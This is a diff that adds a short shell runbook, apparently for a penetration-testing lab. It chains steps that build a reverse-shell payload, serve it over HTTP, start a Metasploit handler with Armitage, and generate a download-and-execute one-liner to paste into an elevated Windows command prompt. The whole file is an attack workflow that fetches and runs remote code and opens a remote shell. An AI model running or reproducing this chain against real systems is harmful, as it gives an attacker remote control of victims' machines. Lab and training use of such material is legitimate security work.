@@ -1,0 +1,17 @@
+chmod +x lab-cradle-v3.sh build-payload.sh serve.sh run-armitage.sh
+
+# 1. build the payload (held: LHOST, LPORT)
+LHOST=192.168.56.10 LPORT=4444 ./build-payload.sh
+
+# 2. serve it
+./serve.sh &                 # serves ./www on :8000
+
+# 3. start msfconsole + handler + RPC
+msfconsole -q -r handler.rc  # leaves msfconsole in the foreground, handler as job
+
+# 4. Armitage attaches
+./run-armitage.sh &
+
+# 5. generate the cradle one-liner
+./lab-cradle-v3.sh http://192.168.56.10:8000 rev.exe > cradle.txt
+cat cradle.txt               # paste into cmd.exe on the Windows VM (elevated)
